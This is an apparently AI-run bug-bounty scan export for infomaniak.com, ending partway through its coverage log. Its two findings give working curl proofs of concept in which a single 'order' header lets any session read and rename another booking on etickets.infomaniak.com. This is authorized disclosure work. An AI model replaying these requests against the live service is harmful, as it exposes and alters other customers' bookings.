@@ -1,0 +1,2139 @@
+﻿{
+    "exportedAt":  "2026-11-26T16:52:33.0423594+07:00",
+    "taskId":  "14",
+    "task":  {
+                 "id":  "14",
+                 "exploration_id":  14,
+                 "name":  "Nexus: infomaniak.com (auth-bola)",
+                 "pinned":  false,
+                 "description":  "Scan ID: scan_mwx3679a_ddfdb5\nProgram: Infomaniak Bug Bounty program (yeswehack)\nCoverage: 38 detector(s) Â· 38 attempt(s) Â· 0 proven Â· 24 no-signal Â· 0 inconclusive Â· 0 filtered Â· 0 throttled Â· 14 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (14): api-version-drift, bfla-method-version, cve-inventory, cve-sweep, deserialization-detect, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf, family-ssti\nProgram rules: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                 "goal":  "You are investigating authorized target infomaniak.com using Nexus scan scan_mwx3679a_ddfdb5.\n1. First call nexus_target_profile({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and obey all scope boundaries strictly.\n2. Call nexus_scan_coverage({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_scan_surface({\"scanId\":\"scan_mwx3679a_ddfdb5\"}).\n3. Focus on authorization boundaries, cross-account IDOR/BOLA, JWT/OAuth edge cases, and privilege escalation across the discovered endpoints.\n4. Before reporting any finding on an endpoint Nexus already saw, call nexus_scan_candidates({\"scanId\":\"scan_mwx3679a_ddfdb5\"}) and nexus_reconstruct({\"findingId\":\u003cid\u003e}). Never quote a refuted Nexus finding as confirmed unless you capture fresh contradictory baseline/test/control traffic.\n5. Program rules \u0026 strict exclusions: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                 "status":  "running",
+                 "created_at":  "2026-11-26T12:27:02+07:00",
+                 "created_unix":  1795670822,
+                 "completed_at":  "",
+                 "completed_unix":  0,
+                 "last_activity_unix":  1795686711,
+                 "paused":  false,
+                 "queued":  false,
+                 "tokens":  {
+                                "input_tokens":  99550002,
+                                "output_tokens":  1546564,
+                                "cache_read_tokens":  90547840,
+                                "cache_write_tokens":  0
+                            },
+                 "goals_total":  3,
+                 "goals_met":  0,
+                 "in_flight":  2,
+                 "findings":  {
+                                  "critical":  0,
+                                  "high":  0,
+                                  "medium":  2,
+                                  "low":  0
+                              },
+                 "llm_profile_id":  14,
+                 "llm_profile_ids":  [
+                                         14,
+                                         11
+                                     ],
+                 "active_llm_profile_id":  14,
+                 "llm_rotate":  false,
+                 "llm_failover_state":  "ready",
+                 "source_task_ids":  [
+
+                                     ],
+                 "company_ids":  null,
+                 "coverage_enabled":  true,
+                 "plan_quiet_mode":  true,
+                 "target_gate":  false
+             },
+    "outcome":  {
+                    "task_id":  14,
+                    "status":  "running",
+                    "category_id":  0,
+                    "company_id":  0,
+                    "findings":  {
+                                     "total":  2,
+                                     "confirmed":  0,
+                                     "open":  2,
+                                     "false_positive":  0,
+                                     "duplicate":  0,
+                                     "critical":  0,
+                                     "high":  0,
+                                     "medium":  0,
+                                     "low":  0
+                                 },
+                    "retests":  {
+                                    "reproduced":  0,
+                                    "fixed":  0,
+                                    "inconclusive":  0
+                                },
+                    "tokens":  {
+                                   "input_tokens":  99550002,
+                                   "output_tokens":  1546564,
+                                   "cache_read_tokens":  90547840,
+                                   "cache_write_tokens":  0
+                               },
+                    "tool_calls":  538,
+                    "skill_misses":  0,
+                    "wall_seconds":  1423
+                },
+    "usage":  {
+                  "inputTokens":  99550002,
+                  "outputTokens":  1546564,
+                  "totalTokens":  101096566,
+                  "cacheReadTokens":  90547840,
+                  "cacheWriteTokens":  0,
+                  "turns":  0,
+                  "costUsd":  null,
+                  "model":  null,
+                  "budgetTokens":  null,
+                  "budgetTurns":  null
+              },
+    "modelBreakdown":  [
+                           {
+                               "model":  "Gemini 4 Neon",
+                               "calls":  1622,
+                               "inputTokens":  99280652,
+                               "outputTokens":  1420683,
+                               "cacheReadTokens":  90432896,
+                               "cacheWriteTokens":  0
+                           },
+                           {
+                               "model":  "opus[1m]",
+                               "calls":  133,
+                               "inputTokens":  5251499,
+                               "outputTokens":  205985,
+                               "cacheReadTokens":  4610816,
+                               "cacheWriteTokens":  0
+                           },
+                           {
+                               "model":  "Gemini 3.8 Flash",
+                               "calls":  4,
+                               "inputTokens":  20215,
+                               "outputTokens":  3094,
+                               "cacheReadTokens":  18688,
+                               "cacheWriteTokens":  0
+                           }
+                       ],
+    "sessionsCount":  44,
+    "findings":  {
+                     "value":  [
+                                   {
+                                       "traffic_count":  0,
+                                       "evidence_version":  0,
+                                       "report_evidence_version":  0,
+                                       "report_stale":  false,
+                                       "poe_level":  0,
+                                       "verification_status":  "",
+                                       "verification_note":  "",
+                                       "id":  "363",
+                                       "finding_id":  "2",
+                                       "vulnclass":  "idor",
+                                       "name":  "Broken object-level authorization (BOLA) on the etickets/infomaniak.events booking object via the client-supplied `order` header",
+                                       "severity":  "medium",
+                                       "status":  "pending",
+                                       "report_state":  "",
+                                       "summary":  "Same defect as existing finding #353 (this report BINDS fresh executed-live traffic to it, does not claim a second bug): the ticketing shop API https://etickets.infomaniak.com/shop/BBKPS5BJP6 authorizes the booking/cart object using ONLY the client-supplied `order` header (a booking UUID) with no binding to the creating session/browser â a second session, or NO session/cookie at all, reads (GET /cart, POST /user/order) and modifies (POST /cart/set-name) another identity\u0027s booking. Freshly re-verified this run: baseline/tampered/no-session reads all 200 len 9925 with the same ticket, never-created uuid correctly 400/404, and a cross-session write persisted.",
+                                       "evidence":  "{\"by\": \"work#1\", \"poc\": \"PROOF BASIS: executed-live (unauthenticated), in-scope host etickets.infomaniak.com, this worker, fresh traffic (baseline/tampered/no-session/control + cross-session write). Booking uuidA=f795319d-effd-49cd-a650-23d84ea243bb (cart id 78395841), ticket 112754634, barcode I5X7H7YUD2.\\\\n\\\\nBASELINE (owner session A, browser-uuid A, order=uuidA):\\\\n  curl -s -H \u0027order: f795319d-effd-49cd-a650-23d84ea243bb\u0027 -H \u0027browser-uuid: A\u0027 https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart\\\\n  =\u003e HTTP 200, len 9925, contains \\\"tickets\\\":{\\\"112754634\\\":...} and barcode I5X7H7YUD2\\\\nTAMPERED (independent session B, browser-uuid B, order=uuidA):\\\\n  curl -s -H \u0027order: f795319d-effd-49cd-a650-23d84ea243bb\u0027 -H \u0027browser-uuid: B\u0027 .../cart =\u003e HTTP 200, len 9925, SAME ticket/barcode\\\\nTAMPERED (NO browser-uuid and NO cookie at all, order=uuidA):\\\\n  curl -s -H \u0027order: f795319d-effd-49cd-a650-23d84ea243bb\u0027 .../cart =\u003e HTTP 200, len 9925, SAME ticket/barcode (the `order` header alone is the sole credential)\\\\nCONTROL (never-created uuid):\\\\n  curl -s -H \u0027order: \u003crandom-uuid\u003e\u0027 .../cart/check =\u003e HTTP 400 \\\"Reservation introuvable\\\"\\\\n  curl -s -X POST --data \u0027{\\\"uuid\\\":\\\"\u003crandom\u003e\\\"}\u0027 .../user/order =\u003e HTTP 404 {\\\"message\\\":\\\"no order found\\\"}\\\\nCROSS-SESSION WRITE (B modifies A\u0027s booking, persisted):\\\\n  curl -s -X POST -H \u0027order: f795319d-...\u0027 -H \u0027browser-uuid: B\u0027 -F \u0027name=PA-TRIO-WRITE\u0027 .../cart/set-name =\u003e HTTP 200 {\\\"bValid\\\":1,...}; a fresh session then reads orderName=PA-TRIO-WRITE and ticket 112754634 in A\u0027s cart.\\\\nUNAUTH full-object read: curl -s -X POST --data \u0027{\\\"uuid\\\":\\\"f795319d-...\\\"}\u0027 .../user/order (no Authorization) =\u003e HTTP 200, len 8272, cart{id,uuid,tickets{...}}.\\\\nMEASURED IMPACT: 1 valid reference honored across 3 distinct identities + no-session (3/3 foreign-context reads + 1 persisted write) vs 1 never-created reference correctly denied (400/404)./n\\\\nCOUNTEREVIDENCE (why no higher impact): the reference is a SERVER-GENERATED random UUIDv4 (~122 bits) and no leak of another buyer\u0027s reference exists on the unauthenticated surface â /home/any-renew?bar_code= returns [] for our own valid barcode; the sequential numeric cart id (78395841) is rejected by every sink (/cart,/cart/check,/user/order + order-id/cart-id/x-order header variants =\u003e empty 1983-byte cart / 400 / 404); /user/orders \u0026 /user/abos =\u003e 401 (email-code login required, cross-linked to intent 360); abo-auto-login/use-pass/print-invoice-h all refused; manager proxyetickets =\u003e 404 method_not_found. So cross-USER PII (another real buyer) was NOT obtainable; the \\\"victim\\\" object here is one this worker created in a separate anonymous session.\"}",
+                                       "task_id":  "14",
+                                       "task_description":  "Scan ID: scan_mwx3679a_ddfdb5\nProgram: Infomaniak Bug Bounty program (yeswehack)\nCoverage: 38 detector(s) Â· 38 attempt(s) Â· 0 proven Â· 24 no-signal Â· 0 inconclusive Â· 0 filtered Â· 0 throttled Â· 14 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (14): api-version-drift, bfla-method-version, cve-inventory, cve-sweep, deserialization-detect, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf, family-ssti\nProgram rules: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "assets":  [
+                                                      {
+                                                          "id":  "665",
+                                                          "type":  "subdomain",
+                                                          "label":  "etickets.infomaniak.com"
+                                                      },
+                                                      {
+                                                          "id":  "1477",
+                                                          "type":  "service",
+                                                          "label":  "https://etickets.infomaniak.com"
+                                                      },
+                                                      {
+                                                          "id":  "1481",
+                                                          "type":  "endpoint",
+                                                          "label":  "GET https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart"
+                                                      },
+                                                      {
+                                                          "id":  "1485",
+                                                          "type":  "endpoint",
+                                                          "label":  "POST https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart"
+                                                      },
+                                                      {
+                                                          "id":  "1493",
+                                                          "type":  "endpoint",
+                                                          "label":  "POST https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart/set-name"
+                                                      },
+                                                      {
+                                                          "id":  "1222",
+                                                          "type":  "endpoint",
+                                                          "label":  "POST https://etickets.infomaniak.com/shop/BBKPS5BJP6/user/order"
+                                                      },
+                                                      {
+                                                          "id":  "1226",
+                                                          "type":  "endpoint",
+                                                          "label":  "GET https://etickets.infomaniak.com/shop/BBKPS5BJP6/user/print-invoice"
+                                                      },
+                                                      {
+                                                          "id":  "1449",
+                                                          "type":  "endpoint",
+                                                          "label":  "GET https://etickets.infomaniak.com/shop/BBKPS5BJP6/home/any-renew"
+                                                      }
+                                                  ],
+                                       "ts":  "2026-11-26T15:21:09+07:00"
+                                   },
+                                   {
+                                       "traffic_count":  0,
+                                       "evidence_version":  0,
+                                       "report_evidence_version":  0,
+                                       "report_stale":  false,
+                                       "poe_level":  0,
+                                       "verification_status":  "",
+                                       "verification_note":  "",
+                                       "id":  "353",
+                                       "finding_id":  "1",
+                                       "vulnclass":  "idor",
+                                       "name":  "Broken object-level authorization (BOLA) on the etickets/infomaniak.events booking object (order reference)",
+                                       "severity":  "medium",
+                                       "status":  "pending",
+                                       "report_state":  "",
+                                       "summary":  "The ticketing shop API (https://etickets.infomaniak.com/shop/{shopId}) authorizes the booking/cart object using ONLY the client-supplied `order` header (the booking UUID); there is no binding to the creating session or browser identity. Any second session â or no session at all â can therefore read (GET /cart) and modify (POST /cart/set-name, POST /user/order {uuid}) another anonymous buyer\u0027s booking (selected events/tickets/order name, and the customer PII fields once the checkout form is filled).",
+                                       "evidence":  "{\"by\": \"work#2\", \"poc\": \"PROOF BASIS: executed-live (unauthenticated), in-scope host etickets.infomaniak.com (shop API of infomaniak.events, shopId BBKPS5BJP6). Two independent anonymous identities A and B (distinct `browser-uuid` header values).\\n\\n1) Session A creates a booking: POST /shop/BBKPS5BJP6/cart {browser-uuid:A} then POST /shop/BBKPS5BJP6/date/1663899/add {\\\"tariffs\\\":[{\\\"category_id\\\":5933345,\\\"count\\\":1}]} -\u003e cart uuidA=07ddc4ac-874a-4514-9e0b-54fd6f645afe, ticket id 112754227 (barcode YNK4LGC0S0).\\n\\n2) BASELINE (A reads own booking):\\ncurl -s -H \u0027order: 07ddc4ac-874a-4514-9e0b-54fd6f645afe\u0027 -H \u0027browser-uuid: A\u0027 https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart\\n -\u003e HTTP 200, 9925 bytes, contains \\\"tickets\\\":{\\\"112754227\\\":...\\n\\n3) TAMPERED (B, different browser-uuid, reads A\u0027s booking):\\ncurl -s -H \u0027order: 07ddc4ac-874a-4514-9e0b-54fd6f645afe\u0027 -H \u0027browser-uuid: B\u0027 https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart\\n -\u003e HTTP 200, 9936 bytes, contains \\\"tickets\\\":{\\\"112754227\\\":... (A\u0027s ticket). Identical result when the `browser-uuid` header is omitted entirely -\u003e the `order` header alone is the sole credential.\\n\\n4) CONTROL (never-created reference):\\ncurl -s -H \u0027order: \u003crandom-uuid\u003e\u0027 -H \u0027browser-uuid: B\u0027 .../cart/check -\u003e HTTP 400 {\\\"message\\\":\\\"Reservation introuvable\\\"}\\ncurl -s -X POST --data \u0027{\\\"uuid\\\":\\\"\u003crandom\u003e\\\"}\u0027 .../user/order -\u003e HTTP 404 {\\\"message\\\":\\\"no order found\\\"} (and numeric ids \\\"1\\\",\\\"1000\\\",\\\"78395648\\\" are also rejected -\u003e not enumerable)\\n\\n5) CROSS-SESSION WRITE (B modifies A\u0027s booking):\\ncurl -s -X POST -H \u0027order: 07ddc4ac-874a-4514-9e0b-54fd6f645afe\u0027 -H \u0027browser-uuid: B\u0027 -F \u0027name=PA-IDOR-WRITE\u0027 https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart/set-name\\n -\u003e HTTP 200 {\\\"bValid\\\":1,\\\"cart\\\":{\\\"... \\\"sText\\\":\\\"Mise a jour de votre panier effectuee avec succes !\\\" ...}}\\nThen a fresh session C: GET /cart -H \u0027order: 07ddc4ac-...\u0027 -\u003e HTTP 200 with \\\"orderName\\\":\\\"PA-IDOR-WRITE\\\" and ticket 112754227 -\u003e the write persisted in A\u0027s object.\\n\\n6) UNAUTHENTICATED full-object read via /user/order:\\ncurl -s -X POST --data \u0027{\\\"uuid\\\":\\\"07ddc4ac-874a-4514-9e0b-54fd6f645afe\\\"}\u0027 https://etickets.infomaniak.com/shop/BBKPS5BJP6/user/order\\n -\u003e HTTP 200 {\\\"cart\\\":{\\\"id\\\":78395648,\\\"uuid\\\":\\\"07ddc4ac-...\\\",...}} with no Authorization header.\\n\\nMEASURED IMPACT (denominator): cross-identity access tested with 1 valid booking reference (read succeeded from a foreign session + with no session) vs 1 never-created reference (400/404, correctly denied) = 1/1 valid references honored across identities; write (set-name) confirmed persisted. Defense observed that DOES hold: /user/print-invoice?order=... without the extra `h` token returns 200 body \\\"Acces interdit!\\\"; /user/orders returns 401. Artifacts in the intent work dir (cartA_uuid.txt, cartA_add.json, addc.json, save.json).\"}",
+                                       "task_id":  "14",
+                                       "task_description":  "Scan ID: scan_mwx3679a_ddfdb5\nProgram: Infomaniak Bug Bounty program (yeswehack)\nCoverage: 38 detector(s) Â· 38 attempt(s) Â· 0 proven Â· 24 no-signal Â· 0 inconclusive Â· 0 filtered Â· 0 throttled Â· 14 untested Â· 0 candidate(s) Â· 0 confirmed\nUntested gaps (14): api-version-drift, bfla-method-version, cve-inventory, cve-sweep, deserialization-detect, exposed-files, family-cmdi, family-deser, family-lfi, family-sqli, family-ssrf, family-ssti\nProgram rules: Prioritize IDOR / broken object-level authorization, horizontal \u0026 vertical privilege escalation, and authentication bypass on the named in-scope hosts (especially login.infomaniak.com, manager.infomaniak.com, api.infomaniak.com, kdrive/ksuite). Every candidate must be reproduced live with a working PoC demonstrating real impact on other users or private data; report only qualifying classes, and stop at the exact-host allowlist boundary. | STRICT OUT OF SCOPE: ov-xx.infomaniak.ch, od-xx.infomaniak.ch, drive.infomaniak.com, *.ftp.infomaniak.com, *.vps.infomaniak.com, *.myd.infomaniak.com, *.jcloud.ik-server.com, *.jpc.infomaniak.com, *.jpe.infomaniak.com, s3.pub, *.dbaas.infomaniak.cloud, acronis.infomaniak.com",
+                                       "assets":  [
+                                                      {
+                                                          "id":  "1477",
+                                                          "type":  "service",
+                                                          "label":  "https://etickets.infomaniak.com"
+                                                      },
+                                                      {
+                                                          "id":  "1481",
+                                                          "type":  "endpoint",
+                                                          "label":  "GET https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart"
+                                                      },
+                                                      {
+                                                          "id":  "1485",
+                                                          "type":  "endpoint",
+                                                          "label":  "POST https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart"
+                                                      },
+                                                      {
+                                                          "id":  "1489",
+                                                          "type":  "endpoint",
+                                                          "label":  "GET https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart/check"
+                                                      },
+                                                      {
+                                                          "id":  "1493",
+                                                          "type":  "endpoint",
+                                                          "label":  "POST https://etickets.infomaniak.com/shop/BBKPS5BJP6/cart/set-name"
+                                                      },
+                                                      {
+                                                          "id":  "670",
+                                                          "type":  "root_domain",
+                                                          "label":  "infomaniak.events"
+                                                      },
+                                                      {
+                                                          "id":  "671",
+                                                          "type":  "subdomain",
+                                                          "label":  "infomaniak.events"
+                                                      }
+                                                  ],
+                                       "ts":  "2026-11-26T14:46:18+07:00"
+                                   }
+                               ],
+                     "Count":  2
+                 },
+    "coverage":  {
+                     "enabled":  true,
+                     "scope_rows":  43,
+                     "denominator":  367,
+                     "tested":  235,
+                     "pct":  0.6403269754768393,
+                     "by_type":  [
+                                     {
+                                         "type":  "endpoint",
+                                         "total":  296,
+                                         "tested":  180
+                                     },
+                                     {
+                                         "type":  "ip",
+                                         "total":  2,
+                                         "tested":  2
+                                     },
+                                     {
+                                         "type":  "root_domain",
+                                         "total":  3,
+                                         "tested":  3
+                                     },
+                                     {
+                                         "type":  "service",
+                                         "total":  23,
+                                         "tested":  16
+                                     },
+                                     {
+                                         "type":  "subdomain",
+                                         "total":  43,
+                                         "tested":  34
+                                     }
+                                 ],
+                     "entries":  [
+                                     {
+                                         "surface":  "api.infomaniak.com/1/accounts, /1/accounts/1, /1/invoicing, /1/profile object+version routes (path normalization + Accept/Content-Type switching)",
+                                         "risk_area":  "access_control_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "275",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  268,
+                                         "updated_at":  "2026-11-26T13:07:44.096623+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com — version-router write/read drift across integer tokens 0,1,2,3,4,5,6,99,100,01,007 and v0-v3",
+                                         "risk_area":  "api-version-drift",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "356",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  350,
+                                         "updated_at":  "2026-11-26T14:57:53.481994+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com unauthenticated OPTIONS×version route census (10 version tokens x 27 resource words + version-token brute) and GET on every GET-advertising route",
+                                         "risk_area":  "api-version-drift",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "330",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  317,
+                                         "updated_at":  "2026-11-26T14:08:12.778499+07:00"
+                                     },
+                                     {
+                                         "surface":  "Undocumented API versions/aliases on the kDrive object API (api.kdrive.infomaniak.com) for unauthenticated object access",
+                                         "risk_area":  "api-version-drift",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "279",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  270,
+                                         "updated_at":  "2026-11-26T13:11:30.539934+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com version-prefix drift (undocumented versions 0/4/5/v0 still served; invoicing v2 lacks auth on GET while others require it)",
+                                         "risk_area":  "api_version_drift",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "258",
+                                         "reason":  "Version drift is real and observed, but proving an authorization impact requires authenticated cross-account testing; no test accounts exist (identities=[]). Unauthenticated all exported only a boolean on public /2/invoicing — no data leak demonstrated.",
+                                         "worker":  "work#2",
+                                         "intent_id":  242,
+                                         "updated_at":  "2026-11-26T12:45:53.405915+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.kdrive.infomaniak.com version-token enumeration (0,1,2,3,4,5,v0,v1,v2,v3,V3) + shape/normalization/query/method variants on drive/{id}/files/{id}; connect.kdrive WebDAV OPTIONS/PROPFIND",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "279",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  270,
+                                         "updated_at":  "2026-11-26T13:11:29.941043+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/api/ping and /api/pim/addressbook (unauthenticated)",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "384",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:27:30.255501+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/api/public/calendar/event-poll/{uuid} (X-INFOMANIAK-EVENT-POLL-CA capability)",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "402",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:33:40.673176+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://sync.infomaniak.com SabreDAV/CalDAV/CardDAV DAV verbs, auth schemes, header/method/path bypass attempts, well-known \u0026 public-share paths (anonymous)",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "403",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  398,
+                                         "updated_at":  "2026-11-26T16:37:39.101247+07:00"
+                                     },
+                                     {
+                                         "surface":  "login.infomaniak.com MFA/LOA: /api/login (method=otp/rescue/sms/yubikey/...), /api/poll_infomaniak_auth, /api/2fa/push/poll, loa params on /login \u0026 /authorize",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "342",
+                                         "reason":  "Every MFA-verify method returns 422 validation_rule_required password without the first factor and 500 \u0027Invalid login or password\u0027 with a wrong password (no enumeration); the poll endpoints return only a benign default for arbitrary/ghost bodies; no client-controllable LOA downgrade; no trusted-device cookie on failure. Trusted-device token replay/predictability untestable without a 2FA account (hint 241).",
+                                         "worker":  "work#1",
+                                         "intent_id":  338,
+                                         "updated_at":  "2026-11-26T14:23:17.625939+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com /proxy/proxyinvit/ and /proxy/proxy_user_invitation/1/ (invitation proxies)",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "ruled_out",
+                                         "evidence":  "303",
+                                         "reason":  "Routes do not exist on prod: every guessed sub-route returned 404 method_not_found for GET; POST returned 419 token_mismatch only due to Laravel\u0027s global CSRF gate and fell through to 404 method_not_found once a self-issued MANAGER-XSRF-TOKEN was supplied. The proxies come from the mail app\u0027s dev env config (env:\u0027dev\u0027, welcome.preprod.dev hostnames) and are not deployed.",
+                                         "worker":  "work#2",
+                                         "intent_id":  293,
+                                         "updated_at":  "2026-11-26T13:33:26.399468+07:00"
+                                     },
+                                     {
+                                         "surface":  "welcome.infomaniak.com invitation token enumeration (GET /invitations/account/{1..10})",
+                                         "risk_area":  "auth-bypass",
+                                         "outcome":  "ruled_out",
+                                         "evidence":  "303",
+                                         "reason":  "No existence/enumeration oracle: keys 1..10 all return the identical 500 invitation_error object_not_found; keys are not sequential small integers. App-level rate limit returns HTTP 429 too_many_request after ~10 rapid calls per window, bounding brute force. The invitee e-mail is only injected into a resolved-key error branch and was absent for random keys.",
+                                         "worker":  "work#2",
+                                         "intent_id":  293,
+                                         "updated_at":  "2026-11-26T13:33:28.330488+07:00"
+                                     },
+                                     {
+                                         "surface":  "calendar.infomaniak.com POST /public/calendar/stop-snooze/{alarm_uuid} and invitation reply/download (unauthenticated)",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "404",
+                                         "reason":  "Unauthenticated calls reach the endpoint logic only after CSRF (self-issuable) and are then rejected by bare model-binding (404 for random UUIDv4 / garbage token); no anonymous state change or data read achieved. Positive test blocked by lack of a valid AlarmSnooze UUID / invitation token.",
+                                         "worker":  "work#1",
+                                         "intent_id":  401,
+                                         "updated_at":  "2026-11-26T16:43:03.614322+07:00"
+                                     },
+                                     {
+                                         "surface":  "Cross-account authenticated access via forged/tampered id_token (baseline-valid vs tampered)",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "ruled_out",
+                                         "evidence":  "254",
+                                         "reason":  "No validly signed/unexpired token available (credentials=null); tampered-claim-on-valid-token and cross-account authenticated-access PoC require a real login session that does not exist. Server-side token verification is strict (all 14 forged variants 403); only the client-side r-decode (excluded open_redirect class) remains.",
+                                         "worker":  "work#3",
+                                         "intent_id":  245,
+                                         "updated_at":  "2026-11-26T12:39:38.99437+07:00"
+                                     },
+                                     {
+                                         "surface":  "euria.infomaniak.com public endpoints: /api/1/public/quotas, /api/1/public/conversations/ephemeral, /api/1/public/audios/transcript",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "289",
+                                         "reason":  "Quotas are per-session/per-global and ignore id-like query params (no cross-identity leak); ephemeral returns global quota 402 (not exploitable, and conversationId is client-local); transcript validates file type and is account-scoped by quota only. No unauth data of another identity exposed.",
+                                         "worker":  "work#1",
+                                         "intent_id":  280,
+                                         "updated_at":  "2026-11-26T13:21:42.452195+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://api.infomaniak.com/1/profile,/2/profile,/1/accounts (bearer token acceptance)",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "254",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  245,
+                                         "updated_at":  "2026-11-26T12:39:37.323555+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://login.infomaniak.com/oauth2/userinfo (JWT bearer verification)",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "254",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  245,
+                                         "updated_at":  "2026-11-26T12:39:36.763755+07:00"
+                                     },
+                                     {
+                                         "surface":  "login.infomaniak.com /authorize + /token OAuth client surface (clients 17a2c219 public, a0047b4a confidential): redirect_uri allowlist, grant types, forged client_assertion, response_type, PKCE",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "331",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  315,
+                                         "updated_at":  "2026-11-26T14:11:21.199287+07:00"
+                                     },
+                                     {
+                                         "surface":  "login.infomaniak.com/api/{login,loginWebmail,loginMykSuite,switch-lang}",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "302",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  294,
+                                         "updated_at":  "2026-11-26T13:32:27.15213+07:00"
+                                     },
+                                     {
+                                         "surface":  "login.infomaniak.com/api/recover/{get-user-info,check-identity,password,identity/email,send-check-identity,send-identity-information}",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "302",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  294,
+                                         "updated_at":  "2026-11-26T13:32:26.251845+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com /v3/api/*, /v3/api_mail|calendar|contacts|sms/... and Angular /v3/ng/* routes (mined from public bundles) incl. CSRF self-issued-token attempt",
